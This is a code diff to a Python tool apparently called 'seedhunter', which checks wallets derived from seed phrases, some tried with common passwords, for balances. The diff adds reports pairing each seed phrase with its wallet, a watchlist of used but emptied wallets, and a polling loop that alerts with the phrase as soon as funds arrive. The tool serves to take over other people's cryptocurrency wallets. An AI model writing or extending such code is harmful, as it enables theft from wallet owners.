@@ -18,12 +18,16 @@ plain bloom false positive (received == 0). `--deep` runs the full sweep.
 from __future__ import annotations
 
 import json
+import os
 import time
 import urllib.error
 import urllib.request
 
 from . import core
 from .store import Store
+
+BASE = os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+RUNTIME = os.environ.get("SEEDHUNTER_RUNTIME") or os.path.join(BASE, "runtime")
 
 UA = {"User-Agent": "seedhunter/1.0"}
 PASS_PHRASES = ["", "1234", "password", "12345678", "123456"]
@@ -227,6 +231,7 @@ def verify_pending(db_path: str, limit: int = 20, notify=None, deep: bool = Fals
     st = Store(db_path)
     rows = st.pending_hits()[:limit]
     confirmed = 0
+    live_rows, used_rows, dead_rows = [], [], []
     for hid, phrase, chain, addr, _source in rows:
         p = probe(chain, addr)
         if p["balance"] is None:
@@ -247,12 +252,79 @@ def verify_pending(db_path: str, limit: int = 20, notify=None, deep: bool = Fals
             if notify:
                 notify.send(msg)
             confirmed += 1
+            live_rows.append((phrase, first["chain"], first["addr"], fmt_probe(first["chain"], p)))
         else:
             st.db.execute("UPDATE hits SET balance='0', tokens=? WHERE id=?",
                           (json.dumps(p), hid))
+            line = f"{phrase} | {chain}: {addr} | {fmt_probe(chain, p)}"
             if p["received"]:
                 print(f"  ~  {chain:6} {addr}  used wallet, now empty "
                       f"(received={p['received']}, tx={p['tx']})")
+                used_rows.append(line)
             else:
                 print(f"  .  {chain:6} {addr}  bloom false positive (never funded)")
+                dead_rows.append(line)
+    _write_report(live_rows, used_rows, dead_rows)
     return confirmed
+
+
+def _write_report(live: list, used: list, dead: list) -> None:
+    """One text file with the hits grouped by what they are worth.
+
+    runtime/hits_report.txt : LIVE / used-empty / false-positive sections
+    runtime/watchlist.txt   : used-empty wallets only, `chain|addr|phrase`
+                              (real wallets that may receive funds again)
+    """
+    os.makedirs(RUNTIME, exist_ok=True)
+    stamp = time.strftime("%Y-%m-%d %H:%M:%SZ", time.gmtime())
+    with open(os.path.join(RUNTIME, "hits_report.txt"), "a", encoding="utf-8") as fh:
+        fh.write(f"\n=== verified {stamp} ===\n")
+        fh.write(f"LIVE (balance > 0): {len(live)}\n")
+        for line in live:
+            fh.write(f"  LIVE  {line}\n")
+        fh.write(f"USED, now empty (real wallet): {len(used)}\n")
+        for line in used:
+            fh.write(f"  USED  {line}\n")
+        fh.write(f"FALSE POSITIVE (never funded): {len(dead)}\n")
+        for line in dead:
+            fh.write(f"  DEAD  {line}\n")
+    if used:
+        with open(os.path.join(RUNTIME, "watchlist.txt"), "a", encoding="utf-8") as fh:
+            for line in used:
+                parts = line.split(" | ")
+                phrase = parts[0]
+                chain, addr = parts[1].split(": ", 1)
+                fh.write(f"{chain}|{addr}|{phrase}\n")
+
+
+def watch_once(db_path: str, notify=None, limit: int = 500) -> dict:
+    """Re-probe wallets that are REAL but empty; alert if balance arrived.
+
+    Only rows the verifier marked "used wallet, now empty" are polled, so the
+    noise of bloom false positives costs nothing.
+    """
+    st = Store(db_path)
+    rows = st.db.execute(
+        "SELECT id, phrase, chain, addr, tokens FROM hits WHERE balance='0' "
+        "ORDER BY id DESC LIMIT ?", (limit,)).fetchall()
+    checked = live = 0
+    for hid, phrase, chain, addr, toks in rows:
+        try:
+            meta = json.loads(toks or "{}")
+        except Exception:
+            meta = {}
+        if not isinstance(meta, dict) or not (meta.get("received") or 0) > 0:
+            continue
+        p = probe(chain, addr)
+        checked += 1
+        if p["balance"] is None:
+            continue
+        if p["balance"] > 0:
+            st.db.execute("UPDATE hits SET balance=?, tokens=? WHERE id=?",
+                          (str(p["balance"]), json.dumps(p), hid))
+            line = f"LIVE WALLET (was empty)\n{phrase}\n{chain}: {addr}\n{fmt_probe(chain, p)}"
+            print("  " + line.replace("\n", " | "))
+            if notify:
+                notify.live(phrase, chain, addr, str(p["balance"]))
+            live += 1
+    return {"checked": checked, "live": live}
